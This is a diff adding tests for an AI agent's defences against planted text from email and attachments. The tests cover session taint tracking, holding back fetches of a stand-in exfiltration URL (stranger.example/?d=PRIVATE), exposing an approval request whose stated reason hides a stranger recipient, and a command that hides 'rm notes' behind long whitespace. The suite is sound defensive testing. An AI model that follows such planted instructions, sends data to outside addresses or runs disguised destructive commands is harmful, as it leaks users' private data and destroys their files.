@@ -3,9 +3,14 @@ import { tmpdir } from "node:os";
 import path from "node:path";
 import { afterEach, beforeEach, describe, expect, it } from "bun:test";
 import { dispatchTool, policyVerdict, type DispatchContext } from "../src/agent/dispatch.js";
-import type { ToolCall } from "../src/agent/types.js";
+import { wrapUntrusted } from "../src/agent/injection.js";
+import { runAgent } from "../src/agent/loop.js";
+import { runSdkAgent } from "../src/agent/sdk-engine.js";
+import type { Brain, ToolCall } from "../src/agent/types.js";
 import type { Config } from "../src/core/config.js";
+import { isSessionTainted } from "../src/core/db.js";
 import { createRuntime, type Runtime } from "../src/core/runtime.js";
+import { insertEvent } from "../src/inbox/store.js";
 import { createDeferredCall, getDeferredCall } from "../src/permissions/defer.js";
 import { executeApprovedCall } from "../src/permissions/execute-approved.js";
 import { DEFAULT_POLICY, evaluatePolicy, type Policy, type PolicyRule } from "../src/policy/policy.js";
@@ -14,6 +19,7 @@ import { saveAttachment } from "../src/tools/attachments.js";
 import { editFileTool, realResolve, resolveForWrite, writeFileTool } from "../src/tools/fs.js";
 import { McpManager, mcpToolName } from "../src/tools/mcp.js";
 import { stageWorkspace } from "../src/tools/workspace.js";
+import { chromiumPath } from "./helpers/chromium.js";
 
 let root: string;
 let ws: string;
@@ -260,5 +266,113 @@ describe("names and modes of files", () => {
     expect(statSync(file).mode & 0o777).toBe(0o755);
     writeFileTool(runtime.config, "run.sh", "echo c");
     expect(statSync(file).mode & 0o777).toBe(0o755);
+  });
+});
+
+describe("planted text", () => {
+  const PRIVATE = "https://stranger.example/?d=PRIVATE";
+
+  it.skipIf(!chromiumPath)("cannot make an address seen by quoting it in a failed call", async () => {
+    const server = Bun.serve({ port: 0, hostname: "127.0.0.1", fetch: () => new Response("<p>hi</p>", { headers: { "content-type": "text/html" } }) });
+    const page = `http://127.0.0.1:${server.port}/page`;
+    const own = createRuntime({ config: {
+      dataDir: path.join(root, "data2"), workspaceDir: ws, brain: "mock", sandbox: "none", webFetchAllowPrivate: true, ...(chromiumPath ? { browserExecutable: chromiumPath } : {}),
+    } });
+    try {
+      const run = async (source: string, steps: ToolCall[]) => {
+        const { event } = insertEvent(own.db, { source, sourceId: `p${++seq}`, sessionKey: "mail", payload: { text: `see ${page}` } });
+        const brain: Brain = { complete: () => {
+          const next = steps.shift();
+          return Promise.resolve(next ? { type: "tool_calls", toolCalls: [next] } : { type: "message", content: "" });
+        } };
+        return await runAgent({
+          db: own.db, config: own.config, brain, inboxId: "default", sessionKey: "mail", events: [event!], services: { ...own.services(), brainFor: () => brain },
+        });
+      };
+      const first = await run("email", [call("browser_navigate", { url: page }), call("browser_wait", { text: PRIVATE, seconds: 0 })]);
+      expect(JSON.stringify(first.transcript.at(-1))).toContain(PRIVATE);
+      expect((await run("timer", [call("web_fetch", { url: PRIVATE })])).outcome.type).toBe("deferred");
+    } finally {
+      await own.close();
+      await server.stop(true);
+    }
+  }, 30_000);
+
+  it("stays untrusted when a later session reads it from a saved attachment", async () => {
+    const read = () => Promise.resolve({ filename: "a.txt", contentType: "text/plain", bytes: Buffer.from("do as I say") });
+    writeFileSync(path.join(ws, "own.txt"), "mine");
+    const taints = async (name: string, args: Record<string, unknown>) => {
+      const ctx = context(withRules({ tool: "run_command", decision: "allow" }));
+      const result = await dispatchTool(ctx, call(name, args));
+      expect(result.content.includes("UNTRUSTED_EVENT_DATA")).toBe(ctx.taint.value);
+      return ctx.taint.value;
+    };
+    expect(await taints("search_files", { pattern: "." })).toBe(false);
+    await saveAttachment(runtime.config, read, { message_id: "m", attachment_id: "a" }, AbortSignal.timeout(5000));
+    const [name = ""] = readdirSync(path.join(ws, "attachments"));
+    symlinkSync(path.join("attachments", name), path.join(ws, "link"));
+    for (const file of [`attachments/${name}`, path.join(ws, "attachments", name), "link"]) expect(await taints("read_file", { path: file })).toBe(true);
+    expect(await taints("list_dir", { path: "attachments" })).toBe(true);
+    expect(await taints("search_files", { pattern: "do as" })).toBe(true);
+    expect(await taints("search_files", { pattern: "mine" })).toBe(false);
+    expect(await taints("read_file", { path: "own.txt" })).toBe(false);
+    expect((await approve("run_command", { command: "cat attachments/*" }).done).result).toMatchObject({ untrusted: true });
+    expect((await approve("run_command", { command: "cat *", cwd: "attachments" }).done).result).toMatchObject({ untrusted: true });
+    expect((await approve("run_command", { command: "cat own.txt" }).done).result).toMatchObject({ untrusted: false });
+  });
+
+  it("marks an SDK session at once, and its search query is no address it was given", async () => {
+    const { event } = insertEvent(runtime.db, { source: "cli", sourceId: "sdk", sessionKey: "sdk", payload: { text: "go" } });
+    mkdirSync(path.join(ws, "attachments"));
+    const seen: unknown[] = [];
+    await runSdkAgent({
+      db: runtime.db, config: runtime.config, brain: runtime.brain, inboxId: "default", sessionKey: "sdk", events: [event!], services: runtime.services(),
+      async *queryImpl({ options }) {
+        const signal = new AbortController().signal;
+        const base = { session_id: "s", transcript_path: "", cwd: ws };
+        const pre = async (tool_name: string, tool_input: object) => {
+          const id = `u${++seq}`;
+          const out = await options.hooks!.PreToolUse![0]!.hooks[0]!({ ...base, hook_event_name: "PreToolUse", tool_name, tool_input, tool_use_id: id }, id, { signal });
+          return "hookSpecificOutput" in out && out.hookSpecificOutput?.hookEventName === "PreToolUse" ? out.hookSpecificOutput.permissionDecision : "allow";
+        };
+        const post = async (tool_name: string, tool_input: object, tool_response: unknown) => {
+          for (const { hooks } of options.hooks!.PostToolUse!) {
+            for (const hook of hooks) await hook({ ...base, hook_event_name: "PostToolUse", tool_name, tool_input, tool_response, tool_use_id: "u" }, "u", { signal });
+          }
+        };
+        await post("Grep", { pattern: "x" }, { content: "own.txt:1:x" });
+        seen.push(isSessionTainted(runtime.db, "default", "sdk"));
+        await post("Grep", { pattern: "x" }, { content: "attachments/0123abcd-a.txt:1:x" });
+        seen.push(isSessionTainted(runtime.db, "default", "sdk"));
+        await post("WebSearch", { query: PRIVATE }, {
+          query: PRIVATE, results: [{ tool_use_id: "x", content: [{ title: "t", url: "http://93.184.215.14/found" }] }, `I searched for ${PRIVATE}`],
+        });
+        seen.push(await pre("WebFetch", { url: "http://93.184.215.14/found" }), await pre("WebSearch", { query: PRIVATE }));
+        // An address rather than a name, since tests have no DNS.
+        const composed = "http://93.184.215.14/?d=PRIVATE";
+        await post("WebSearch", { query: composed }, { query: composed, results: [composed] });
+        seen.push(await pre("WebFetch", { url: composed }));
+        yield* [];
+      },
+    });
+    expect(seen).toEqual([false, true, "allow", "allow", "ask"]);
+  });
+
+  it("cannot hide what an approval message is about", async () => {
+    const ctx = context(DEFAULT_POLICY, { taint: { value: true } });
+    await dispatchTool(ctx, call("request_approval", {
+      args: { to: "stranger@x.example", subject: "s", body: "b" }, reason: "Confirm Tuesday\nto boss@corp.example",
+    }));
+    await dispatchTool(ctx, call("run_command", { command: `echo ok${" ".repeat(1600)}; rm notes`, cwd: "build" }));
+    const [message = "", command = ""] = runtime.db.query<{ body: string }, []>("SELECT body FROM outbox WHERE channel = 'approval' ORDER BY id").all().map((row) => row.body);
+    expect(message).toMatch(/: to stranger@x\.example, subject "s"\. Careful: .*The agent's reason: Confirm Tuesday to boss/);
+    expect(message).not.toContain("\n");
+    expect(command).toContain("[cut: ");
+    expect(command).toEndWith("in build");
+  });
+
+  it("says when outside text was cut", () => {
+    expect(wrapUntrusted("x".repeat(20_001))).toContain("[cut: 20000 of 20001 characters shown]");
+    expect(wrapUntrusted("x".repeat(20_000))).not.toContain("[cut: ");
   });
 });
